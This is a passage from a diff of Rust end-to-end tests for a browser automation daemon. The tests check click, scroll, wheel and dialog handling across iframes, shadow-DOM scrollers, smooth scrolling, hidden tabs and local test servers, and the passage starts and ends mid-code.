+            &json!({ "id": "launch", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "open",
+                "action": "navigate",
+                "url": scroll_page_url(ABSOLUTE_CLICK_PAGE)
+            }),
+            &mut state,
+        )
+        .await,
+    );
+
+    assert_success(
+        &execute_command(
+            &json!({ "id": "click-escaped", "action": "click", "selector": "#escaped" }),
+            &mut state,
+        )
+        .await,
+    );
+    let resp = execute_command(
+        &json!({
+            "id": "read-escaped",
+            "action": "evaluate",
+            "script": "window.__escaped === true"
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_eq!(
+        get_data(&resp)["result"],
+        true,
+        "the click must reach a button painted outside its static overflow ancestor: {resp}"
+    );
+
+    assert_success(
+        &execute_command(
+            &json!({ "id": "click-contained", "action": "click", "selector": "#contained" }),
+            &mut state,
+        )
+        .await,
+    );
+    let resp = execute_command(
+        &json!({
+            "id": "read-contained",
+            "action": "evaluate",
+            "script": "window.__contained === true"
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_eq!(
+        get_data(&resp)["result"],
+        true,
+        "the click must scroll a button its positioned overflow ancestor clips: {resp}"
+    );
+
+    let _ = execute_command(&json!({ "id": "close", "action": "close" }), &mut state).await;
+}
+
+/// A click inside an iframe whose target sits within the window viewport but is
+/// clipped by an outer scroll container scrolls that container into view first.
+#[tokio::test]
+#[ignore]
+async fn e2e_click_scrolls_iframe_clipped_by_outer_scroll_container() {
+    let (_env, _dir) = scroll_test_environment();
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "launch", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+    let page = concat!(
+        "<!doctype html><html><body style='margin:0'>",
+        "<div id='outer' style='width:400px;height:200px;overflow:auto;border:1px solid #000'>",
+        "<iframe id='f' style='width:360px;height:800px;border:0;display:block' srcdoc=\"",
+        "<!doctype html><html><body style='margin:0;height:800px'>",
+        "<button id='mid' style='position:absolute;top:400px;left:20px' onclick='window.__mid=true'>Mid</button>",
+        "<button id='low' style='position:absolute;top:700px;left:20px' onclick='window.__low=true'>Low</button>",
+        "</body></html>\"></iframe>",
+        "</div></body></html>"
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "open", "action": "navigate", "url": scroll_page_url(page) }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "frame", "action": "frame", "selector": "#f" }),
+            &mut state,
+        )
+        .await,
+    );
+
+    assert_success(
+        &execute_command(
+            &json!({ "id": "click-mid", "action": "click", "selector": "#mid" }),
+            &mut state,
+        )
+        .await,
+    );
+    let resp = execute_command(
+        &json!({ "id": "read-mid", "action": "evaluate", "script": "window.__mid === true" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_eq!(
+        get_data(&resp)["result"],
+        true,
+        "clicking a clipped iframe target within the viewport must scroll the outer container: {resp}"
+    );
+
+    assert_success(
+        &execute_command(
+            &json!({ "id": "click-low", "action": "click", "selector": "#low" }),
+            &mut state,
+        )
+        .await,
+    );
+    let resp = execute_command(
+        &json!({ "id": "read-low", "action": "evaluate", "script": "window.__low === true" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_eq!(
+        get_data(&resp)["result"],
+        true,
+        "clicking a target near the bottom of a tall clipped iframe must reach it: {resp}"
+    );
+
+    let _ = execute_command(&json!({ "id": "close", "action": "close" }), &mut state).await;
+}
+
+const SLOTTED_SHADOW_SCROLLER_PAGE: &str = concat!(
+    "<!doctype html><html><body style='margin:0'>",
+    "<div id='underneath' style='position:fixed;top:340px;left:0;width:400px;height:140px;z-index:-1'>under</div>",
+    "<div id='open-host'><button id='open-slot' onclick='window.__open=true'>Open</button></div>",
+    "<div id='closed-host'><button id='closed-slot' onclick='window.__closed=true'>Closed</button></div>",
+    "<script>",
+    "const os = document.getElementById('open-host').attachShadow({ mode: 'open' });",
+    "os.innerHTML = \"<div style='width:240px;height:100px;overflow:auto;scroll-behavior:smooth'><div style='height:360px'></div><slot></slot></div>\";",
+    "const cs = document.getElementById('closed-host').attachShadow({ mode: 'closed' });",
+    "cs.innerHTML = \"<div style='width:240px;height:100px;overflow:auto;scroll-behavior:smooth'><div style='height:360px'></div><slot></slot></div>\";",
+    "</script></body></html>"
+);
+
+/// Clicking slotted targets clipped by open or closed shadow-root scrollers scrolls
+/// each shadow scroller into view even when the target sits within the window viewport.
+#[tokio::test]
+#[ignore]
+async fn e2e_click_scrolls_slotted_target_in_shadow_scroller() {
+    let (_env, _dir) = scroll_test_environment();
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "launch", "action": "launch", "headless": true, "smoothScrolling": true }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "open",
+                "action": "navigate",
+                "url": scroll_page_url(SLOTTED_SHADOW_SCROLLER_PAGE)
+            }),
+            &mut state,
+        )
+        .await,
+    );
+
+    assert_success(
+        &execute_command(
+            &json!({ "id": "click-open", "action": "click", "selector": "#open-slot" }),
+            &mut state,
+        )
+        .await,
+    );
+    let resp = execute_command(
+        &json!({ "id": "read-open", "action": "evaluate", "script": "window.__open === true" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_eq!(
+        get_data(&resp)["result"],
+        true,
+        "clicking a slotted button inside an open shadow scroller must reach it: {resp}"
+    );
+
+    assert_success(
+        &execute_command(
+            &json!({ "id": "click-closed", "action": "click", "selector": "#closed-slot" }),
+            &mut state,
+        )
+        .await,
+    );
+    let resp = execute_command(
+        &json!({ "id": "read-closed", "action": "evaluate", "script": "window.__closed === true" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_eq!(
+        get_data(&resp)["result"],
+        true,
+        "clicking a slotted button inside a closed shadow scroller must reach it: {resp}"
+    );
+
+    let _ = execute_command(&json!({ "id": "close", "action": "close" }), &mut state).await;
+}
+
+/// Firefox click preflight also scrolls slotted targets clipped by open or closed
+/// shadow-root scrollers when the target sits within the window viewport.
+#[tokio::test]
+#[ignore = "requires FIREFOX_BIN; run serially"]
+async fn e2e_firefox_click_scrolls_slotted_target_in_shadow_scroller() {
+    required_firefox_binary();
+    let tmp = tempfile::tempdir().unwrap();
+    let _env = firefox_test_environment(tmp.path());
+    let fixture = firefox_fixture().await;
+    let mut state = DaemonState::new();
+    launch_firefox(&mut state, json!({ "smoothScrolling": true })).await;
+    firefox_open(&mut state, &format!("{}slotted-scroll.html", fixture.url)).await;
+
+    assert_success(
+        &firefox_command(
+            &mut state,
+            json!({ "id": "click-open", "action": "click", "selector": "#open-slot" }),
+        )
+        .await,
+    );
+    assert_eq!(
+        firefox_eval(&mut state, "window.__open === true").await,
+        json!(true),
+        "Firefox must click a slotted button clipped by an open shadow scroller"
+    );
+
+    assert_success(
+        &firefox_command(
+            &mut state,
+            json!({ "id": "click-closed", "action": "click", "selector": "#closed-slot" }),
+        )
+        .await,
+    );
+    assert_eq!(
+        firefox_eval(&mut state, "window.__closed === true").await,
+        json!(true),
+        "Firefox must click a slotted button clipped by a closed shadow scroller"
+    );
+
+    firefox_close(&mut state).await;
+}
+
+/// A Firefox the test started itself keeps Firefox's own smooth scrolling, and
+/// the attached session still lands each scroll in one jump.
+#[tokio::test]
+#[ignore = "requires FIREFOX_BIN; run serially"]
+async fn e2e_firefox_attached_scroll_is_instant() {
+    required_firefox_binary();
+    let tmp = tempfile::tempdir().unwrap();
+    let _env = firefox_test_environment(tmp.path());
+    let fixture = firefox_fixture().await;
+    let firefox = start_running_firefox(&["about:blank"]);
+    let target = format!("http://127.0.0.1:{}", firefox.bidi_port);
+    let mut state = DaemonState::new();
+    assert_success(
+        &firefox_command(
+            &mut state,
+            json!({ "id": "attach", "action": "launch", "cdpUrl": target }),
+        )
+        .await,
+    );
+    firefox_open(&mut state, &format!("{}scroll.html", fixture.url)).await;
+
+    assert_success(
+        &firefox_command(
+            &mut state,
+            json!({ "id": "scroll", "action": "scroll", "direction": "down", "amount": 1200 }),
+        )
+        .await,
+    );
+    assert_eq!(
+        firefox_scroll_offset(&mut state, "read-scroll").await,
+        1200,
+        "scroll must land in one jump on an attached Firefox whose page scrolls smoothly"
+    );
+
+    assert_eq!(
+        firefox_eval(&mut state, RESET_SCROLL_SCRIPT).await,
+        json!(0),
+        "the reset must land at the top"
+    );
+
+    assert_success(
+        &firefox_command(
+            &mut state,
+            json!({ "id": "scrollintoview", "action": "scrollintoview", "selector": "#deep" }),
+        )
+        .await,
+    );
+    assert!(
+        firefox_scroll_offset(&mut state, "read-scrollintoview").await > 1500,
+        "scrollintoview must reach #deep in one jump on an attached Firefox"
+    );
+
+    firefox_close(&mut state).await;
+}
+
+/// A page whose click starts a smooth scroll and then opens `confirm()`, so the
+/// click returns while the page is still animating and a dialog waits.
+const SMOOTH_SCROLL_CONFIRM_CLICK_PAGE: &str = concat!(
+    "<!doctype html><html><head><style>",
+    "html{scroll-behavior:smooth}body{margin:0;height:6000px}",
+    "</style></head><body>",
+    "<button id='go' onclick=\"window.scrollBy(0, 1500); confirm('Proceed?')\">Go</button>",
+    "</body></html>"
+);
+
+/// A page whose click starts a smooth scroll and opens `confirm()` from a timer,
+/// so the click returns before the dialog exists.
+const SMOOTH_SCROLL_DEFERRED_CONFIRM_CLICK_PAGE: &str = concat!(
+    "<!doctype html><html><head><style>",
+    "html{scroll-behavior:smooth}body{margin:0;height:6000px}",
+    "</style></head><body>",
+    "<button id='go' onclick=\"window.scrollBy(0, 1500); setTimeout(() => confirm('Later?'), 50)\">Go</button>",
+    "</body></html>"
+);
+
+/// A page whose click never stops scrolling: every animation frame moves it.
+const ENDLESS_SCROLL_CLICK_PAGE: &str = concat!(
+    "<!doctype html><html><head><style>",
+    "body{margin:0;height:100000px}",
+    "</style></head><body><button id='spin'>Spin</button><script>",
+    "document.getElementById('spin').addEventListener('click', () => {",
+    "const step = () => { window.scrollBy(0, 5); requestAnimationFrame(step); };",
+    "requestAnimationFrame(step);",
+    "});",
+    "</script></body></html>"
+);
+
+/// Fails when a response carries a warning, printing it for diagnosis.
+fn assert_no_warning(resp: &Value) {
+    assert!(resp["warning"].is_null(), "unexpected warning: {resp}");
+}
+
+/// A parent page on `127.0.0.1` with a tall cross-origin child on `localhost`
+/// that animates its own scrolls.
+async fn start_smooth_oopif_server() -> (u16, tokio::task::JoinHandle<()>) {
+    use tokio::io::{AsyncReadExt, AsyncWriteExt};
+
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let port = listener.local_addr().unwrap().port();
+    let handle = tokio::spawn(async move {
+        for _ in 0..200 {
+            let Ok((mut stream, _)) = listener.accept().await else {
+                break;
+            };
+            tokio::spawn(async move {
+                let mut buf = vec![0u8; 8192];
+                let n = stream.read(&mut buf).await.unwrap_or(0);
+                let req = String::from_utf8_lossy(&buf[..n]);
+                let path = req
+                    .lines()
+                    .next()
+                    .and_then(|l| l.split_whitespace().nth(1))
+                    .unwrap_or("/");
+                let body = match path {
+                    "/" => format!(
+                        "<!doctype html><html><head><style>body{{margin:0;height:4000px}}\
+                         </style></head><body>\
+                         <iframe id='oopif' src='http://localhost:{port}/child.html' \
+                         style='width:600px;height:400px'></iframe>\
+                         </body></html>"
+                    ),
+                    "/child.html" => concat!(
+                        "<!doctype html><html><head><style>",
+                        "html{scroll-behavior:smooth}body{margin:0;height:5000px}",
+                        "</style></head><body></body></html>"
+                    )
+                    .to_string(),
+                    _ => "not found".to_string(),
+                };
+                let resp = format!(
+                    "HTTP/1.1 200 OK\r\nContent-Type: text/html\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{body}",
+                    body.len()
+                );
+                let _ = stream.write_all(resp.as_bytes()).await;
+            });
+        }
+    });
+
+    (port, handle)
+}
+
+/// A page whose click starts a smooth scroll and navigates away mid-animation.
+async fn start_mid_scroll_navigation_server() -> (u16, tokio::task::JoinHandle<()>) {
+    use tokio::io::{AsyncReadExt, AsyncWriteExt};
+
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let port = listener.local_addr().unwrap().port();
+    let handle = tokio::spawn(async move {
+        for _ in 0..200 {
+            let Ok((mut stream, _)) = listener.accept().await else {
+                break;
+            };
+            tokio::spawn(async move {
+                let mut buf = vec![0u8; 8192];
+                let n = stream.read(&mut buf).await.unwrap_or(0);
+                let req = String::from_utf8_lossy(&buf[..n]);
+                let path = req
+                    .lines()
+                    .next()
+                    .and_then(|l| l.split_whitespace().nth(1))
+                    .unwrap_or("/");
+                let body = match path {
+                    "/start" => concat!(
+                        "<!doctype html><html><head><style>",
+                        "html{scroll-behavior:smooth}body{margin:0;height:6000px}",
+                        "</style></head><body><button id='go'>Go</button><script>",
+                        "document.getElementById('go').addEventListener('click', () => {",
+                        "window.scrollBy(0, 1500);",
+                        "location.href = '/done';",
+                        "});",
+                        "</script></body></html>"
+                    ),
+                    "/done" => "<!doctype html><html><body><p id='done'>done</p></body></html>",
+                    _ => "not found",
+                };
+                let resp = format!(
+                    "HTTP/1.1 200 OK\r\nContent-Type: text/html\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{body}",
+                    body.len()
+                );
+                let _ = stream.write_all(resp.as_bytes()).await;
+            });
+        }
+    });
+
+    (port, handle)
+}
+
+/// With native smooth scrolling kept on, `scroll` and `wheel` return only once
+/// the animation they started has settled.
+#[tokio::test]
+#[ignore]
+async fn e2e_smooth_wheel_and_scroll_settle_before_return() {
+    let (_env, _dir) = scroll_test_environment();
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "launch",
+                "action": "launch",
+                "headless": true,
+                "smoothScrolling": true
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "open",
+                "action": "navigate",
+                "url": scroll_page_url(TALL_SMOOTH_SCROLL_PAGE)
+            }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let resp = execute_command(
+        &json!({ "id": "scroll", "action": "scroll", "direction": "down", "amount": 1200 }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_no_warning(&resp);
+    assert_eq!(
+        scroll_offset(&mut state, "read-scroll").await,
+        1200,
+        "scroll must return once its smooth animation has settled"
+    );
+
+    let resp = execute_command(
+        &json!({ "id": "reset", "action": "evaluate", "script": RESET_SCROLL_SCRIPT }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_eq!(
+        get_data(&resp)["result"],
+        0,
+        "the reset must land at the top: {resp}"
+    );
+
+    let resp = execute_command(
+        &json!({ "id": "wheel", "action": "wheel", "x": 300, "y": 300, "deltaY": 700 }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_no_warning(&resp);
+    assert_eq!(
+        scroll_offset(&mut state, "read-wheel").await,
+        700,
+        "wheel must return once its smooth animation has settled"
+    );
+
+    let _ = execute_command(&json!({ "id": "close", "action": "close" }), &mut state).await;
+}
+
+/// A scroll inside a cross-origin frame waits for that frame's own smooth
+/// animation, so the frame is at its target offset when the command returns.
+#[tokio::test]
+#[ignore]
+async fn e2e_oopif_smooth_scroll_settles_before_return() {
+    let (port, server) = start_smooth_oopif_server().await;
+    let (_env, _dir) = scroll_test_environment();
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "launch",
+                "action": "launch",
+                "headless": true,
+                "smoothScrolling": true
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "open",
+                "action": "navigate",
+                "url": format!("http://127.0.0.1:{port}/")
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    wait_for_oopif_frame(&mut state, "/child.html").await;
+
+    assert_success(
+        &execute_command(
+            &json!({ "id": "frame", "action": "frame", "selector": "#oopif" }),
+            &mut state,
+        )
+        .await,
+    );
+    let resp = execute_command(
+        &json!({ "id": "scroll", "action": "scroll", "direction": "down", "amount": 1000 }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_no_warning(&resp);
+    let resp = execute_command(
+        &json!({ "id": "read", "action": "evaluate", "script": "Math.round(window.scrollY)" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_eq!(
+        get_data(&resp)["result"],
+        1000,
+        "the cross-origin frame must settle on its target offset: {resp}"
+    );
+
+    let _ = execute_command(&json!({ "id": "close", "action": "close" }), &mut state).await;
+    server.abort();
+}
+
+/// Input sent to a tab the browser no longer shows returns promptly and without
+/// a warning, because a hidden document never animates its scrolls. The session
+/// is pinned first, so the tab created below is registered without becoming the
+/// session's target.
+#[tokio::test]
+#[ignore]
+async fn e2e_hidden_tab_input_returns_promptly_without_warning() {
+    let (env, _dir) = scroll_test_environment();
+    env.set("AGENT_BROWSER_SESSION", "e2e-hidden-tab-input");
+    env.remove("AGENT_BROWSER_PIN_TAB");
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "launch", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "open",
+                "action": "navigate",
+                "url": scroll_page_url(TALL_SMOOTH_SCROLL_PAGE)
+            }),
+            &mut state,
+        )
+        .await,
+    );
+
+    assert_success(
+        &execute_command(
+            &json!({ "id": "pin", "action": "tab_list", "settings": { "pin-tab": true } }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let browser_client = state.browser.as_ref().unwrap().client.clone();
+    let created = browser_client
+        .send_command(
+            "Target.createTarget",
+            Some(json!({ "url": "data:text/html,<p id='fg'>foreground tab</p>" })),
+            None,
+        )
+        .await
+        .expect("Target.createTarget should succeed");
+    let foreground_target = created["targetId"]
+        .as_str()
+        .expect("targetId should be a string")
+        .to_string();
+    browser_client
+        .send_command(
+            "Target.activateTarget",
+            Some(json!({ "targetId": foreground_target })),
+            None,
+        )
+        .await
+        .expect("Target.activateTarget should succeed");
+
+    tokio::time::sleep(std::time::Duration::from_millis(500)).await;
+    let resp = execute_command(&json!({ "id": "tabs", "action": "tab_list" }), &mut state).await;
+    assert_success(&resp);
+    let scrolling_tab = get_data(&resp)["tabs"]
+        .as_array()
+        .and_then(|tabs| {
+            tabs.iter().find(|tab| {
+                tab["url"]
+                    .as_str()
+                    .is_some_and(|url| url.starts_with("data:text/html;base64,"))
+            })
+        })
+        .unwrap_or_else(|| panic!("the scrolling tab must still be listed: {resp}"));
+    assert_eq!(
+        scrolling_tab["active"], true,
+        "the session must stay on its own tab while the foreground tab takes over: {resp}"
+    );
+
+    let resp = execute_command(
+        &json!({ "id": "visibility", "action": "evaluate", "script": "document.visibilityState" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_eq!(
+        get_data(&resp)["result"],
+        "hidden",
+        "the session's tab must be hidden for this test to mean anything: {resp}"
+    );
+
+    let started = std::time::Instant::now();
+    let resp = execute_command(
+        &json!({ "id": "scroll", "action": "scroll", "direction": "down", "amount": 600 }),
+        &mut state,
+    )
+    .await;
+    let elapsed = started.elapsed();
+    assert_success(&resp);
+    assert_no_warning(&resp);
+    assert!(
+        elapsed < std::time::Duration::from_millis(1500),
+        "scroll on a hidden tab took {elapsed:?}: {resp}"
+    );
+
+    let started = std::time::Instant::now();
+    let resp = execute_command(
+        &json!({ "id": "press", "action": "press", "key": "PageDown" }),
+        &mut state,
+    )
+    .await;
+    let elapsed = started.elapsed();
+    assert_success(&resp);
+    assert_no_warning(&resp);
+    assert!(
+        elapsed < std::time::Duration::from_millis(1500),
+        "press on a hidden tab took {elapsed:?}: {resp}"
+    );
+
+    let _ = execute_command(&json!({ "id": "close", "action": "close" }), &mut state).await;
+}
+
+/// A click that starts a smooth scroll and leaves `confirm()` open returns
+/// promptly with `dialogOpened`, instead of waiting on the still-moving page.
+#[tokio::test]
+#[ignore]
+async fn e2e_click_starting_scroll_and_confirm_dialog_returns_promptly() {
+    let (_env, _dir) = scroll_test_environment();
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "launch",
+                "action": "launch",
+                "headless": true,
+                "smoothScrolling": true,
+                "settings": { "no-auto-dialog": true }
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "open",
+                "action": "navigate",
+                "url": scroll_page_url(SMOOTH_SCROLL_CONFIRM_CLICK_PAGE)
+            }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let started = std::time::Instant::now();
+    let resp = execute_command(
+        &json!({ "id": "click", "action": "click", "selector": "#go" }),
+        &mut state,
+    )
+    .await;
+    let elapsed = started.elapsed();
+    assert_success(&resp);
+    assert!(
+        elapsed < std::time::Duration::from_millis(2000),
+        "a click that opens a dialog took {elapsed:?}: {resp}"
+    );
+    assert_eq!(
+        get_data(&resp)["dialogOpened"],
+        json!(true),
+        "the click must report the open dialog: {resp}"
+    );
+    assert!(
+        !resp["warning"]
+            .as_str()
+            .unwrap_or_default()
+            .contains("still scrolling"),
+        "an open dialog must not be reported as a still-scrolling warning: {resp}"
+    );
+
+    assert_success(
+        &execute_command(
+            &json!({ "id": "dismiss", "action": "dialog", "response": "dismiss" }),
+            &mut state,
+        )
+        .await,
+    );
+    let _ = execute_command(&json!({ "id": "close", "action": "close" }), &mut state).await;
+}
+
+/// A click that starts a smooth scroll and opens `confirm()` from a timer
+/// returns before the dialog exists, so the settle wait has to notice the
+/// dialog opening and end the wait without a still-scrolling warning.
+#[tokio::test]
+#[ignore]
+async fn e2e_async_confirm_dialog_during_scroll_ends_settle_promptly() {
+    let (_env, _dir) = scroll_test_environment();
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "launch",
+                "action": "launch",
+                "headless": true,
+                "smoothScrolling": true,
+                "settings": { "no-auto-dialog": true }
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "open",
+                "action": "navigate",
+                "url": scroll_page_url(SMOOTH_SCROLL_DEFERRED_CONFIRM_CLICK_PAGE)
+            }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let started = std::time::Instant::now();
+    let resp = execute_command(
+        &json!({ "id": "click", "action": "click", "selector": "#go" }),
+        &mut state,
+    )
+    .await;
+    let elapsed = started.elapsed();
+    assert_success(&resp);
+    assert!(
+        get_data(&resp)["dialogOpened"].is_null(),
+        "the click must return before the timer opens the dialog: {resp}"
+    );
+    assert!(
+        elapsed < std::time::Duration::from_millis(1500),
+        "the dialog that opens during the scroll must end the wait, which took {elapsed:?}: {resp}"
+    );
+    assert!(
+        !resp["warning"]
+            .as_str()
+            .unwrap_or_default()
+            .contains("still scrolling"),
+        "a dialog that opens during the settle must not be reported as still scrolling: {resp}"
+    );
+
+    assert_success(
+        &execute_command(
+            &json!({ "id": "dismiss", "action": "dialog", "response": "dismiss" }),
+            &mut state,
+        )
+        .await,
+    );
+    let _ = execute_command(&json!({ "id": "close", "action": "close" }), &mut state).await;
+}
+
+/// A click whose scroll is cut short by a navigation returns cleanly, with no
+/// still-scrolling warning and no wedged page.
+#[tokio::test]
+#[ignore]
+async fn e2e_click_navigating_mid_scroll_gives_no_warning() {
+    let (port, server) = start_mid_scroll_navigation_server().await;
+    let (_env, _dir) = scroll_test_environment();
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "launch",
+                "action": "launch",
+                "headless": true,
+                "smoothScrolling": true
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "open",
+                "action": "navigate",
+                "url": format!("http://127.0.0.1:{port}/start")
+            }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let resp = execute_command(
+        &json!({ "id": "click", "action": "click", "selector": "#go" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_no_warning(&resp);
+
+    let _ = execute_command(&json!({ "id": "close", "action": "close" }), &mut state).await;
+    server.abort();
+}
+
+/// A page that scrolls on every frame only costs the click its settle budget:
+/// the command warns after the cap and the page stays usable.
+#[tokio::test]
+#[ignore]
+async fn e2e_endless_scroll_loop_warns_after_cap_without_wedge() {
+    let (env, _dir) = scroll_test_environment();
+    env.remove("AGENT_BROWSER_TEST_CDP_TIMEOUT_MS");
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "launch", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "open",
+                "action": "navigate",
+                "url": scroll_page_url(ENDLESS_SCROLL_CLICK_PAGE)
+            }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let resp = execute_command(
+        &json!({ "id": "click", "action": "click", "selector": "#spin" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert!(
+        resp["warning"]
+            .as_str()
+            .unwrap_or_default()
+            .contains("still scrolling 3s"),
+        "a page that never stops scrolling must warn after the cap: {resp}"
+    );
+
+    let resp = execute_command(
+        &json!({ "id": "read", "action": "evaluate", "script": "1 + 1" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_eq!(
+        get_data(&resp)["result"],
+        2,
+        "the page must stay responsive after the warning: {resp}"
+    );
+
+    let _ = execute_command(&json!({ "id": "close", "action": "close" }), &mut state).await;
+}
+
+/// A button whose click starts a smooth scroll from the top of a tall page.
+const CLICK_SMOOTH_SCROLLTO_PAGE: &str = concat!(
+    "<!doctype html><html><head><style>",
+    "body{margin:0;height:5000px}#go{position:absolute;top:8px;left:8px}",
+    "</style></head><body>",
+    "<button id='go' onclick=\"window.scrollTo({ top: 2000, behavior: 'smooth' })\">Go</button>",
+    "</body></html>"
+);
+
+/// A button whose click defers its smooth scroll to the next animation frame.
+const CLICK_RAF_SMOOTH_SCROLLTO_PAGE: &str = concat!(
+    "<!doctype html><html><head><style>",
+    "body{margin:0;height:5000px}#go{position:absolute;top:8px;left:8px}",
+    "</style></head><body>",
+    "<button id='go' onclick=\"requestAnimationFrame(() => window.scrollTo({ top: 1500, behavior: 'smooth' }))\">Go</button>",
+    "</body></html>"
+);
+
+/// A button that starts a smooth scroll inside an overflow container.
+const OVERFLOW_SMOOTH_SCROLLTO_PAGE: &str = concat!(
+    "<!doctype html><html><head><style>",
+    "body{margin:0}#go{display:block;margin:8px}",
+    "#box{width:300px;height:200px;overflow:auto}#tall{height:2000px}",
+    "</style></head><body><button id='go'>Go</button>",
+    "<div id='box'><div id='tall'></div></div><script>",
+    "document.getElementById('go').addEventListener('click', () => {",
+    "document.getElementById('box').scrollTo({ top: 800, behavior: 'smooth' });",
+    "});",
+    "</script></body></html>"
+);
+
+/// A tall smooth-scrolling page whose input scrolls to a fixed offset when it
+/// takes focus, so `fill` has to wait out that scroll before it returns. The
+/// `input` handler repeats the move after the browser's own focus scroll.
+const SMOOTH_FOCUS_FILL_PAGE: &str = concat!(
+    "<!doctype html><html><head><style>",
+    "html{scroll-behavior:smooth}body{margin:0;height:6000px}",
+    "input{margin-top:3000px;width:160px}",
+    "</style></head><body><input id='target'><script>",
+    "const to = () => window.scrollTo({ top: 2200, behavior: 'smooth' });",
+    "const target = document.getElementById('target');",
+    "target.addEventListener('focus', to);",
+    "target.addEventListener('input', to);",
+    "</script></body></html>"
+);
+
+/// Aborts a test server when the test ends, including when it panics.
+struct LazyServer(tokio::task::JoinHandle<()>);
+
+impl Drop for LazyServer {
+    fn drop(&mut self) {
+        self.0.abort();
+    }
+}
+
+/// Reads one HTTP request head, stopping at the blank line, a 5s stall, or the
+/// 8 KiB bound instead of assuming a single read holds the whole request.
+async fn read_request_head(stream: &mut tokio::net::TcpStream) -> String {
+    const MAX_HEAD: usize = 8 * 1024;
+    const STALL: std::time::Duration = std::time::Duration::from_secs(5);
+    let mut head = Vec::new();
+    let mut buf = [0u8; 512];
+    while head.len() < MAX_HEAD && !head.ends_with(b"\r\n\r\n") {
+        match tokio::time::timeout(STALL, stream.read(&mut buf)).await {
+            Ok(Ok(n)) if n > 0 => head.extend_from_slice(&buf[..n]),
+            _ => break,
+        }
+    }
+    String::from_utf8_lossy(&head).into_owned()
+}
+
+/// A parent page on `127.0.0.1` with a tall cross-origin child on `localhost`
+/// whose button starts a smooth scroll in the frame's own document.
+async fn start_click_smooth_oopif_server() -> (u16, LazyServer) {
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let port = listener.local_addr().unwrap().port();
+    let handle = tokio::spawn(async move {
+        let mut connections = tokio::task::JoinSet::new();
+        for _ in 0..200 {
+            tokio::select! {
+                accepted = listener.accept() => {
+                    let Ok((stream, _)) = accepted else {
+                        break;
+                    };
+                    connections.spawn(serve_click_smooth_oopif(stream, port));
+                }
+                _ = connections.join_next(), if !connections.is_empty() => {}
+            }
+        }
+    });
+
+    (port, LazyServer(handle))
+}
+
+async fn serve_click_smooth_oopif(mut stream: tokio::net::TcpStream, port: u16) {
+    let request = read_request_head(&mut stream).await;
+    let path = request
+        .lines()
+        .next()
+        .and_then(|line| line.split_whitespace().nth(1))
+        .unwrap_or("/");
+    let body = match path {
+        "/" => format!(
+            "<!doctype html><html><head><style>body{{margin:0;height:4000px}}\
+             </style></head><body>\
+             <iframe id='oopif' src='http://localhost:{port}/child.html' \
+             style='width:600px;height:400px'></iframe>\
+             </body></html>"
+        ),
+        "/child.html" => concat!(
+            "<!doctype html><html><head><style>",
+            "html{scroll-behavior:smooth}body{margin:0;height:5000px}",
+            "</style></head><body><button id='go' ",
